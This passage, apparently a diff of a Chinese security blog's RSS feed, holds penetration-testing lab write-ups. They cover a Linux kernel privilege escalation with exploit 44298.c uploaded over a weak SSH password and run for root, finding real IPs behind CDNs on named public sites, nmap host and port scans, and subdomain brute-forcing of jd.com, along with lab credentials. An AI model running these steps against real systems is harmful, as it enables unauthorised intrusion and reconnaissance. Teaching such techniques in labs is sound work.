+<h3 id="2-提权">2. 提权</h3><h4 id="1-登录拓扑图左侧的攻击端用户名密码rootcom1234右击桌面空白处打开快捷菜单单击open-terminal-here选项打开终端如图所示">（1） 登录拓扑图左侧的攻击端，用户名/密码：root/com.1234。右击桌面空白处打开快捷菜单，单击Open Terminal Here选项，打开终端，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="内核漏洞提权：（1） 登录拓扑图左侧的攻击端，用户名/密码：root/com.1234。右击桌面空白处打开快捷菜单，单…"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+</p>
+<h4 id="2-使用kali下的searchsploit命令根据目标主机内核版本linux-440线索搜索对应exp执行命令searchsploit-linux-440-ubuntu搜索系统内核为440的相关漏洞根据信息收集步骤得知目标主机操作系统ubuntu16043内核为440-93目标主机内核小于440-116并且系统版本也符合1604所以使用的exp为44298c如图所示">（2） 使用Kali下的searchsploit命令，根据目标主机内核版本linux 4.4.0线索搜索对应EXP。执行命令searchsploit linux 4.4.0 ubuntu，搜索系统内核为4.4.0的相关漏洞，根据信息收集步骤得知目标主机操作系统Ubuntu16.04.3内核为4.4.0-93，目标主机内核小于4.4.0-116，并且系统版本也符合16.04，所以使用的EXP为44298.c，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-9766914e72c6.webp">
+        <img src="/images/security/sec-9766914e72c6.webp"
+             alt="内核漏洞提权：（2） 使用Kali下的searchsploit命令，根据目标主机内核版本linux 4.4.0线索搜索…"
+             
+             loading="lazy" decoding="async" width="1440" height="327"/>
+    </a>
+</div>
+</p>
+<h4 id="3-定位到exp后下一步要将exp上传至目标主机因为本实验是通过弱口令获取的shell所以执行命令scp-usrshareexploitdbexploitslinuxlocal44298c-tmp上传exp输入yes确认连接并在系统询问时输入mark的密码123456之所以要拷贝到tmp目录是因为通常所有用户对此目录都具有读写权限scp为linux的传输命令如图所示">（3） 定位到EXP后下一步要将EXP上传至目标主机。因为本实验是通过弱口令获取的Shell，所以执行命令scp /usr/share/exploitdb/exploits/linux/local/44298.c <a href="mailto:mark@192.168.1.10">mark@192.168.1.10</a>:/tmp，上传EXP，输入yes确认连接，并在系统询问时输入mark的密码123456。之所以要拷贝到tmp目录，是因为通常所有用户对此目录都具有读写权限，scp为Linux的传输命令，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-de8b21907f5a.webp">
+        <img src="/images/security/sec-de8b21907f5a.webp"
+             alt="内核漏洞提权：（3） 定位到EXP后下一步要将EXP上传至目标主机。因为本实验是通过弱口令获取的Shell，所以执行命…"
+             
+             loading="lazy" decoding="async" width="1440" height="164"/>
+    </a>
+</div>
+</p>
+<h4 id="4-进入目标主机执行命令cd-tmp切换至tmp目录由于上传的exp为c语言程序所以需要执行命令gcc-44298c--o-payload使用gcc编译上传的exp保存至名为payload的文件再执行命令payload运行编译输出的文件此时系统已提升为root权限执行命令whoami进行验证如图所示">（4） 进入目标主机，执行命令cd /tmp，切换至/tmp目录。由于上传的EXP为C语言程序，所以需要执行命令gcc 44298.c -o payload，使用gcc编译上传的EXP保存至名为payload的文件。再执行命令./payload，运行编译输出的文件，此时系统已提升为root权限，执行命令whoami，进行验证，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-d5ef474c7414.webp">
+        <img src="/images/security/sec-d5ef474c7414.webp"
+             alt="内核漏洞提权：（4） 进入目标主机，执行命令cd /tmp，切换至/tmp目录。由于上传的EXP为C语言程序，所以需要…"
+             
+             loading="lazy" decoding="async" width="1399" height="285"/>
+    </a>
+</div>
+</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>信息收集：获取真实 IP</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86-%E8%8E%B7%E5%8F%96%E7%9C%9F%E5%AE%9Eip/</link>
+      <pubDate>Sat, 21 Mar 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86-%E8%8E%B7%E5%8F%96%E7%9C%9F%E5%AE%9Eip/</guid>
+      <description>利用ping、nslookup等命令以及工具判断是否使用了CDN技术，获取真实IP。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>利用ping、nslookup等命令以及工具判断是否使用了CDN技术，获取真实IP。</p>
+<h2 id="知识点">【知识点】</h2><ul>
+<li>站长工具：http://ping.chinaz.com/</li>
+<li>爱站网：https://ping.aizhan.com/</li>
+<li>国外ping探测：https://asm.ca.com/en/ping.php</li>
+</ul>
+<h2 id="实验原理">【实验原理】</h2><p>很多情况下，通过cmd命令可以快速查找到域名对应的IP，最常见的命令ping、nslookup，很多站点处于用户体验和安全的角度，使用CDN加速，将域名解析到CDN。CDN（内容分发网络），一些站点开启了CDN后就会隐藏掉自己真实IP，但在某些需要获取站点真实IP的工作中，这将是一个障碍。
+可通过ping目标主域，观察域名的解析情况，查到站点的IP地址，如果ping的返回结果中IP地址不是相同的，基本上可以判定存在CDN。
+也可通过nslookup命令，查看不同DNS域名解析情况进行对比，不同DNS解析结果若不一致，则很有可能存在CDN。
+可使用工具利用全国多地区的ping服务操作，对比每个地区ping出的IP结果，查看这些IP是否一致，若一致，则极有可能不存在CDN。若IP大多不太一样或者规律性很强，可尝试查询这些IP的归属地，判断是否存在CDN。常用工具：Ping检测-站长工具(<a href="http://ping.chinaz.com/"target="_blank" rel="noopener noreferrer">http://ping.chinaz.com/</a>）、17CE（https://www.17ce.com/）、ipip（https://tools.ipip.net/newping.php），由于步骤类似，本实验只介绍Ping检测-站长工具。</p>
+<blockquote>
+<p>注：由于本实验环境无法连接外部互联网，因此此实验文档只作学员参考使用。</p>
+</blockquote>
+<h2 id="实验设备">【实验设备】</h2><ul>
+<li>主机终端： windows7主机*1台</li>
+</ul>
+<h2 id="实验思路">【实验思路】</h2><ol>
+<li>通过ping命令判断是否存在CDN。</li>
+<li>通过nslookup命令判断是否存在CDN。</li>
+<li>通过Ping检测-站长工具判断是否存在CDN。</li>
+<li>获取真实IP。</li>
+</ol>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-通过ping命令判断是否存在cdn">1. 通过ping命令判断是否存在CDN</h3><h4 id="1-登录操作机用户名密码administratorcom1234单击桌面左下角开始菜单在搜索框中输入cmd输入完成后按下回车键打开命令窗口如图1示命令窗口初始界面如图所示">（1） 登录操作机，用户名/密码：administrator/com.1234。单击桌面左下角【开始】菜单，在搜索框中输入cmd，输入完成后按下回车键，打开命令窗口，如图1示。命令窗口初始界面如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-018d9528cb41.webp">
+        <img src="/images/security/sec-018d9528cb41.webp"
+             alt="信息收集：获取真实 IP：（1） 登录操作机，用户名/密码：administrator/com.1234。单击桌面左下…"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="748" height="903"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6d74c9016916.webp">
+        <img src="/images/security/sec-6d74c9016916.webp"
+             alt="信息收集：获取真实 IP：（1） 登录操作机，用户名/密码：administrator/com.1234。单击桌面左下…"
+             
+             loading="lazy" decoding="async" width="1228" height="789"/>
+    </a>
+</div>
+</p>
+<h4 id="2-由于本实训环境网络限制以下操作可直接在物理机上进行执行命令ping-ping-ping-dflecomcn判断京东阿里某站点是否存在cdn结果如图所示观察域名解析情况可看见京东与阿里都采用了cdn而某站点未采用cdn">（2） 由于本实训环境网络限制，以下操作可直接在物理机上进行。执行命令ping <a href="https://www.jd.com"target="_blank" rel="noopener noreferrer">www.jd.com</a>、ping <a href="https://www.alibaba.com"target="_blank" rel="noopener noreferrer">www.alibaba.com</a>、ping dfle.com.cn，判断京东、阿里、某站点是否存在CDN。结果如图所示，观察域名解析情况，可看见京东与阿里都采用了CDN，而某站点未采用CDN。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-c3fe4fade569.webp">
+        <img src="/images/security/sec-c3fe4fade569.webp"
+             alt="信息收集：获取真实 IP：（2） 由于本实训环境网络限制，以下操作可直接在物理机上进行。执行命令ping www.jd…"
+             
+             loading="lazy" decoding="async" width="988" height="709"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-8d286b67b8f4.webp">
+        <img src="/images/security/sec-8d286b67b8f4.webp"
+             alt="信息收集：获取真实 IP：（2） 由于本实训环境网络限制，以下操作可直接在物理机上进行。执行命令ping www.jd…"
+             
+             loading="lazy" decoding="async" width="868" height="310"/>
+    </a>
+</div>
+</p>
+<h3 id="2-通过nslookup命令判断是否存在cdn">2. 通过nslookup命令判断是否存在CDN</h3><h4 id="1-使用nslookup查看不同dns域名解析情况判断是否存在cdn执行命令nslookup--8888nslookup--114114114114结果如图所示不同的dns解析baiduaddresses的结果都不一致所以可以判定baidu存在dns">（1） 使用nslookup查看不同DNS域名解析情况判断是否存在CDN。执行命令nslookup <a href="https://www.baidu.com"target="_blank" rel="noopener noreferrer">www.baidu.com</a> 8.8.8.8、nslookup <a href="https://www.baidu.com"target="_blank" rel="noopener noreferrer">www.baidu.com</a> 114.114.114.114，结果如图所示，不同的DNS解析baidu，Addresses的结果都不一致，所以可以判定baidu存在DNS。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-7f707500798b.webp">
+        <img src="/images/security/sec-7f707500798b.webp"
+             alt="信息收集：获取真实 IP：（1） 使用nslookup查看不同DNS域名解析情况判断是否存在CDN。执行命令nsloo…"
+             
+             loading="lazy" decoding="async" width="805" height="676"/>
+    </a>
+</div>
+</p>
+<h4 id="2-再执行命令nslookup--8888nslookup--114114114114结果如图所示不同的dns解析某站点addresses的结果都一致所以可以判定某站点不存在dns">（2） 再执行命令nslookup <a href="https://www.dfle.com.cn"target="_blank" rel="noopener noreferrer">www.dfle.com.cn</a> 8.8.8.8、nslookup <a href="https://www.dfle.com.cn"target="_blank" rel="noopener noreferrer">www.dfle.com.cn</a> 114.114.114.114，结果如图所示，不同的DNS解析某站点，Addresses的结果都一致，所以可以判定某站点不存在DNS。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-eea548247198.webp">
+        <img src="/images/security/sec-eea548247198.webp"
+             alt="信息收集：获取真实 IP：（2） 再执行命令nslookup www.dfle.com.cn 8.8.8.8、nslo…"
+             
+             loading="lazy" decoding="async" width="778" height="532"/>
+    </a>
+</div>
+</p>
+<h3 id="3-通过ping检测-站长工具判断是否存在cdn">3. 通过Ping检测-站长工具判断是否存在CDN</h3><h4 id="1-除了命令方式也可借助互联网中公开的服务进行多地ping以此判断是否使用cdn常见的有站长工具爱站网国外ping探索等工具在物理机浏览器地址栏中输入httppingchinazcom访问站长工具在站长工具页面搜索栏中输入想要检测的域名比如wwwbaiducom检测结果显示有独立ip17个且ip大多不一致所以判定该网站存在cdn如图所示除了站长工具外还有其他常用的工具都能进行查询但工具只能作为辅助有一定误报的概率只能作为参考">（1） 除了命令方式，也可借助互联网中公开的服务进行多地ping，以此判断是否使用CDN。常见的有站长工具、爱站网、国外ping探索等工具。在物理机浏览器地址栏中输入http://ping.chinaz.com/，访问站长工具。在站长工具页面搜索栏中输入想要检测的域名，比如www.baidu.com，检测结果显示有独立IP17个且IP大多不一致，所以判定该网站存在CDN，如图所示。除了站长工具外，还有其他常用的工具都能进行查询，但工具只能作为辅助，有一定误报的概率，只能作为参考。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-0424d2979434.webp">
+        <img src="/images/security/sec-0424d2979434.webp"
+             alt="信息收集：获取真实 IP：（1） 除了命令方式，也可借助互联网中公开的服务进行多地ping，以此判断是否使用CDN。常…"
+             
+             loading="lazy" decoding="async" width="1440" height="1048"/>
+    </a>
+</div>
+</p>
+<h3 id="4-获取真实ip">4. 获取真实IP</h3><h4 id="1-非大陆访问很多时候国内的cdn对国外覆盖的并不是很广或者加cdn仅仅是为了加速故此可以利用此特点进行探测通过国外代理访问就能查看真实ip了或者通过国外的dns解析也有可能获得真实的ip">（1） 非大陆访问。很多时候国内的CDN对国外覆盖的并不是很广或者加CDN仅仅是为了加速，故此可以利用此特点进行探测。通过国外代理访问就能查看真实IP了，或者通过国外的DNS解析，也有可能获得真实的IP。</h4><h4 id="2-查看是否有邮件系统一般的邮件系统很多都是在内部没有经过cdn的解析通过利用目标网站的邮箱注册找回密码或者rss订阅等功能查看邮件寻找邮件头中的邮件服务器域名ipping这个邮件服务器的域名就可能获取目标的真实ip但需要注意这里的邮件服务器必须是目标自己的邮件服务器第三方或公共邮件服务器是没有用的">（2） 查看是否有邮件系统。一般的邮件系统很多都是在内部，没有经过CDN的解析，通过利用目标网站的邮箱注册、找回密码或者RSS订阅等功能，查看邮件、寻找邮件头中的邮件服务器域名IP，ping这个邮件服务器的域名，就可能获取目标的真实IP。但需要注意，这里的邮件服务器必须是目标自己的邮件服务器，第三方或公共邮件服务器是没有用的。</h4><h4 id="3-通过查询域名历史信息一般网站从部署到开始使用cdn都有一个过程周期如果较长的话可以通过这类历史解析记录查询等方式获取源站ip查看ip与域名绑定的历史记录可能会存在使用cdn前的记录可以使用在线网站查询httpssecuritytrailscomhttpsxthreatbookcn如图所示">（3） 通过查询域名历史信息。一般网站从部署到开始使用CDN都有一个过程，周期如果较长的话可以通过这类历史解析记录查询等方式获取源站IP，查看IP与域名绑定的历史记录，可能会存在使用CDN前的记录。可以使用在线网站查询（https://securitytrails.com/、https://x.threatbook.cn/），如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-918b6fe3f823.webp">
+        <img src="/images/security/sec-918b6fe3f823.webp"
+             alt="信息收集：获取真实 IP：（3） 通过查询域名历史信息。一般网站从部署到开始使用CDN都有一个过程，周期如果较长的话可…"
+             
+             loading="lazy" decoding="async" width="1440" height="1152"/>
+    </a>
+</div>
+</p>
+<h4 id="4-目标网站app应用如果目标网站有自己的app可以尝试使用fiddler或burp-suite抓取app的请求找寻目标的真实ip">（4） 目标网站APP应用。如果目标网站有自己的APP，可以尝试使用Fiddler或Burp Suite抓取APP的请求，找寻目标的真实IP。</h4>]]></content:encoded>
+    </item>
+    <item>
+      <title>信息收集：旁站与 C 段</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86-%E6%97%81%E7%AB%99c%E6%AE%B5%E4%BF%A1%E6%81%AF/</link>
+      <pubDate>Mon, 16 Mar 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86-%E6%97%81%E7%AB%99c%E6%AE%B5%E4%BF%A1%E6%81%AF/</guid>
+      <description>介绍旁站与 C 段信息的收集思路，通过旁站漏洞迂回获取目标服务器权限。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过Nmap工具扫描服务端存在的旁站和C段等信息。</p>
+<h2 id="知识点">【知识点】</h2><p>旁站、C段</p>
+<h2 id="实验原理">【实验原理】</h2><p>旁站是与目标主机在同一服务器上的不同网站，当目标主机难以攻陷的情况下，可通过查找旁站的漏洞，攻击旁站，然后再提权拿到服务器的最高权限，随之目标主机也被攻破。
+旁站信息收集主要有以下方式：</p>
+<ol>
+<li>通过NMAP扫描获取旁站信息；</li>
+<li>第三方服务获取旁站信息，比较常用的有“站长之家”“Bing搜索”“ZoomEye”，“Shodan”等。</li>
+</ol>
+<p>C段主机是指与目标主机在同一C段的主机。获取目标主机的C段存活主机是信息收集的主要目的，很多单位企业内部服务器可能都会在同一个C段中。在很难找到目标主机互联网漏洞的情况下，可通过攻击C段主机，获取到C段主机的控制权进入到企业内网。如果企业的内网安全隔离及安全防护并无不健全的情况下，可通过C段的主机进行内网渗透，这样就可绕过互联网的防护，对目标进行攻击。
+C段主机信息收集主要有以下方式：</p>
+<ol>
+<li>Nmap扫描获取C段信息；</li>
+<li>搜索引擎收集C段信息；</li>
+</ol>
+<p>本实验通过Nmap工具执行nmap -sV -p 1-65535 192.168.1.10命令，扫描目标主机获取旁站信息，发现对方部署了两个站点。再执行nmap -sn 192.168.1.10/24命令，扫描目标主机获取C段信息，扫描出3个IP存活在192.168.1段中（包含攻击端IP）。</p>
+<h2 id="实验设备">【实验设备】</h2><ul>
+<li>网络设备：交换机*1台</li>
+<li>目标主机：windows2008主机<em>2台、kali2020主机</em>1台。</li>
+</ul>
+<h2 id="软件工具">【软件工具】</h2><p>NMAP</p>
+<h2 id="实验拓扑">【实验拓扑】</h2><p>实验拓扑如图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-c9d2786deecf.webp">
+        <img src="/images/security/sec-c9d2786deecf.webp"
+             alt="信息收集：旁站与 C 段：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="784" height="348"/>
+    </a>
+</div>
+</p>
+<h2 id="实验思路">【实验思路】</h2><ol>
+<li>使用NMAP扫描旁站信息。</li>
+<li>使用NMAP扫描C段信息。</li>
+</ol>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-使用nmap扫描旁站信息">1. 使用NMAP扫描旁站信息</h3><h4 id="1-登录拓扑图右侧上方的目标主机1用户名密码administratorcom1234双击桌面左侧phpstudy图标单击启动按钮启动apache和mysql服务如图所示">（1） 登录拓扑图右侧上方的目标主机1，用户名/密码：administrator/com.1234。双击桌面左侧phpStudy图标，单击【启动】按钮，启动Apache和MySQL服务，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-d50c3f29e27b.webp">
+        <img src="/images/security/sec-d50c3f29e27b.webp"
+             alt="信息收集：旁站与 C 段：（1） 登录拓扑图右侧上方的目标主机1，用户名/密码：administrator/com.1…"
+             
+             loading="lazy" decoding="async" width="811" height="568"/>
+    </a>
+</div>
+</p>
+<h4 id="2-登录拓扑图左侧的攻击端主机用户名密码rootcom1234右击桌面空白处单击快捷菜单中open-terminal-here选项打开终端如图所示">（2） 登录拓扑图左侧的攻击端主机，用户名/密码：root/com.1234，右击桌面空白处，单击快捷菜单中Open Terminal Here选项，打开终端，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="信息收集：旁站与 C 段：（2） 登录拓扑图左侧的攻击端主机，用户名/密码：root/com.1234，右击桌面空白处…"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+</p>
+<h4 id="3-执行命令nmap--sv--p-1-65535-192168110对目标主机1进行全端口扫描确保每个可能开放的端口服务都能识别到可以看到开启http服务的有三个端口分别是808182如图所示">（3） 执行命令nmap -sV -p 1-65535 192.168.1.10，对目标主机1进行全端口扫描，确保每个可能开放的端口服务都能识别到，可以看到开启http服务的有三个端口，分别是80、81、82，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-fc0dabf05dbc.webp">
+        <img src="/images/security/sec-fc0dabf05dbc.webp"
+             alt="信息收集：旁站与 C 段：（3） 执行命令nmap -sV -p 1-65535 192.168.1.10，对目标主机…"
+             
+             loading="lazy" decoding="async" width="1318" height="793"/>
+    </a>
+</div>
+</p>
+<h4 id="4-为了进一步确认结果通过浏览器挨个访问扫描结果的http服务地址单击左上角菜单图标在搜索框中输入fire单击第一个程序firefoxesr打开火狐浏览器如图所示">（4） 为了进一步确认结果，通过浏览器挨个访问扫描结果的http服务地址。单击左上角菜单图标，在搜索框中输入fire，单击第一个程序FirefoxESR，打开火狐浏览器，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-485e5efa90cf.webp">
+        <img src="/images/security/sec-485e5efa90cf.webp"
+             alt="信息收集：旁站与 C 段：（4） 为了进一步确认结果，通过浏览器挨个访问扫描结果的http服务地址。单击左上角菜单图标…"
+             
+             loading="lazy" decoding="async" width="1029" height="633"/>
+    </a>
+</div>
+</p>
+<h4 id="5-通过浏览器分别访问http192168110的808182端口可以看到81和82端口也为同一服务器搭建的网站如图所示">（5） 通过浏览器，分别访问http://192.168.1.10的80，81，82端口，可以看到81和82端口也为同一服务器搭建的网站，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-b22f68bce358.webp">
+        <img src="/images/security/sec-b22f68bce358.webp"
+             alt="信息收集：旁站与 C 段：（5） 通过浏览器，分别访问http://192.168.1.10的80，81，82端口，可…"
+             
+             loading="lazy" decoding="async" width="1440" height="1055"/>
+    </a>
+</div>
+</p>
+<h3 id="2-使用nmap扫描c段信息">2. 使用NMAP扫描C段信息</h3><h4 id="1-在攻击端终端执行命令nmap--sn-19216811024对目标主机的c段进行扫描根据扫描的结果可以判断目标主机的c段还有哪些主机存活收集信息方便内网渗透攻击根据扫描结果可以看到除了攻击端本身之外还存活其他两个主机192168110和192168120如图所示ps-sn只进行主机发现不扫描端口24代表子网掩码2552552550">（1） 在攻击端终端执行命令nmap -sn 192.168.1.10/24，对目标主机的C段进行扫描，根据扫描的结果可以判断目标主机的C段还有哪些主机存活，收集信息方便内网渗透攻击。根据扫描结果可以看到除了攻击端本身之外，还存活其他两个主机192.168.1.10和192.168.1.20，如图所示。（PS:-sn只进行主机发现，不扫描端口，24代表子网掩码255.255.255.0）</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-142a06d78ed5.webp">
+        <img src="/images/security/sec-142a06d78ed5.webp"
+             alt="信息收集：旁站与 C 段：（1） 在攻击端终端执行命令nmap -sn 192.168.1.10/24，对目标主机的C…"
+             
+             loading="lazy" decoding="async" width="949" height="358"/>
+    </a>
+</div>
+</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>信息收集：域名发现</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86-%E5%9F%9F%E5%90%8D%E5%8F%91%E7%8E%B0/</link>
+      <pubDate>Thu, 12 Mar 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86-%E5%9F%9F%E5%90%8D%E5%8F%91%E7%8E%B0/</guid>
+      <description>通过枚举、搜索引擎发现、第三方聚合服务发现、证书透明性信息发现、DNS域传送发现搜集子域名信息。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过枚举、搜索引擎发现、第三方聚合服务发现、证书透明性信息发现、DNS域传送发现搜集子域名信息。</p>
+<h2 id="知识点">【知识点】</h2><ul>
+<li>Layer子域名挖掘机：是一个图形化的工具，内置了很多常见的子域名字典，支持多线程，可以识别域名的真实IP，是子域名枚举常用的工具之一。</li>
+<li>subDomainsBrute：用于渗透测试目标域名收集，高并发DNS暴力枚举，发现其他工具无法探测到的域名，高频扫描每秒DNS请求数可超过1000次。
+很多公开的第三方聚合服务网站都可以进行信息收集，子域名信息是其包含的内容之一，常用的第三方聚合服务网站有DNSdumpster、VirusTotal和Sublist3r。</li>
+<li>证书透明性（Certificate Transparency，CT）:是Google的公开项目，旨在通过让域所有者、CA和域用户对SSL证书的发行和存储进行审查，来纠正这些基于证书的威胁。</li>
+</ul>
+<h2 id="实验原理">【实验原理】</h2><p>本实验通过枚举、搜索引擎发现、第三方聚合服务发现、证书透明性信息发现、DNS域传送发现等手段搜集子域名信息，进行下一步的利用。</p>
+<blockquote>
+<p>注：由于本实验环境无法连接外部互联网，因此此实验文档只作学员参考使用。</p>
+</blockquote>
+<h2 id="实验设备">【实验设备】</h2><ul>
+<li>主机终端：windows2008主机<em>1台、kali2020主机</em>1台。</li>
+</ul>
+<h2 id="软件工具">【软件工具】</h2><p>subDomainsBrute、Sublist3r</p>
+<h2 id="实验拓扑">【实验拓扑】</h2><p>实验拓扑如图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-5745122177a8.webp">
+        <img src="/images/security/sec-5745122177a8.webp"
+             alt="信息收集：域名发现：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="662" height="274"/>
+    </a>
+</div>
+</p>
+<h2 id="实验思路">【实验思路】</h2><ol>
+<li>通过子域名枚举发现子域名。</li>
+<li>通过搜索引擎发现子域名。</li>
+<li>通过第三方聚合服务发现子域名。</li>
+<li>通过证书透明性信息发现子域名。</li>
+<li>通过DNS域传送发现子域名。</li>
+</ol>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-通过子域名枚举发现子域名">1. 通过子域名枚举发现子域名</h3><h4 id="1-登录拓扑图左侧的操作机1用户名密码root-com1234右击桌面空白处单击快捷菜单中open-terminal-here选项打开终端如图所示">（1） 登录拓扑图左侧的操作机1，用户名/密码:root /com.1234。右击桌面空白处，单击快捷菜单中Open Terminal Here选项，打开终端，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="信息收集：域名发现：（1） 登录拓扑图左侧的操作机1，用户名/密码:root /com.1234。右击桌面空白处，单击…"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+</p>
+<h4 id="2-执行命令ls查看当前目录的文件可以看见subdomainsbrute工具subdomainsbrute工具用于渗透测试目标域名收集高并发dns暴力枚举能发现其他工具无法探测到的域名高频扫描每秒dns请求数可超过1000次执行命令cd-subdomainsbrute-master进入该目录下如图所示">（2） 执行命令ls，查看当前目录的文件，可以看见subDomainsBrute工具（subDomainsBrute工具用于渗透测试目标域名收集，高并发DNS暴力枚举，能发现其他工具无法探测到的域名，高频扫描每秒DNS请求数可超过1000次）。执行命令cd subDomainsBrute-master，进入该目录下，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-73dcbd706574.webp">
+        <img src="/images/security/sec-73dcbd706574.webp"
+             alt="信息收集：域名发现：（2） 执行命令ls，查看当前目录的文件，可以看见subDomainsBrute工具（subDom…"
+             
+             loading="lazy" decoding="async" width="741" height="273"/>
+    </a>
+</div>
+</p>
+<h4 id="3-执行命令python3-subdomainsbrutepy-对该域名wwwjdcom进行子域名收集再执行命令ls可发现扫描到的子域名都在对应域名的txt文件里如图所示">（3） 执行命令python3 subDomainsBrute.py <a href="https://www.jd.com"target="_blank" rel="noopener noreferrer">www.jd.com</a>，对该域名（www.jd.com）进行子域名收集。再执行命令ls，可发现扫描到的子域名都在对应域名的txt文件里，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-c6e389235678.webp">
+        <img src="/images/security/sec-c6e389235678.webp"
+             alt="信息收集：域名发现：（3） 执行命令python3 subDomainsBrute.py www.jd.com，对该域…"
+             
+             loading="lazy" decoding="async" width="1440" height="510"/>
+    </a>
+</div>
+</p>
+<h4 id="4-为了进一步确认结果用命令打开生成的txt文件执行命令cat-发现存在大量子域名结果如图所示">（4） 为了进一步确认结果，用命令打开生成的txt文件，执行命令cat <a href="https://www.jd.com.txt"target="_blank" rel="noopener noreferrer">www.jd.com.txt</a>，发现存在大量子域名，结果如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-c9ec9a8beb06.webp">
+        <img src="/images/security/sec-c9ec9a8beb06.webp"
+             alt="信息收集：域名发现：（4） 为了进一步确认结果，用命令打开生成的txt文件，执行命令cat www.jd.com.tx…"
+             
+             loading="lazy" decoding="async" width="880" height="1063"/>
+    </a>
+</div>
+</p>
+<h3 id="2-通过搜索引擎发现子域名">2. 通过搜索引擎发现子域名</h3><h4 id="1-登录拓扑图右侧的操作机2用户名密码administratorcom1234打开桌面的火狐浏览器访问百度搜索引擎在搜索框中输入siteqianxincom查看其子域名信息如图所示由于实训环境网络限制本步骤可在物理机的浏览器中执行">（1） 登录拓扑图右侧的操作机2，用户名/密码:administrator/com.1234。打开桌面的火狐浏览器，访问百度搜索引擎，在搜索框中输入site:qianxin.com，查看其子域名信息，如图所示（由于实训环境网络限制，本步骤可在物理机的浏览器中执行）。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-2e9860a2727b.webp">
+        <img src="/images/security/sec-2e9860a2727b.webp"
+             alt="信息收集：域名发现：（1） 登录拓扑图右侧的操作机2，用户名/密码:administrator/com.1234。打开…"
+             
+             loading="lazy" decoding="async" width="1096" height="1306"/>
+    </a>
+</div>
+</p>
+<h3 id="3-第三方聚合服务发现子域名">3. 第三方聚合服务发现子域名</h3><h4 id="1-在操作机1中重新打开一个终端执行命令ls可以看见名为sublist3r-master的工具sublist3r-master是一个使用python编写的工具它可以帮助渗透测试人员对目标域名收集以及获取其子域名如图所示">（1） 在操作机1中重新打开一个终端，执行命令ls，可以看见名为Sublist3r-master的工具，（Sublist3r-master是一个使用Python编写的工具，它可以帮助渗透测试人员对目标域名收集以及获取其子域名），如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-3c11c2532434.webp">
+        <img src="/images/security/sec-3c11c2532434.webp"
+             alt="信息收集：域名发现：（1） 在操作机1中重新打开一个终端，执行命令ls，可以看见名为Sublist3r-master的…"
+             
+             loading="lazy" decoding="async" width="402" height="73"/>
+    </a>
+</div>
+</p>
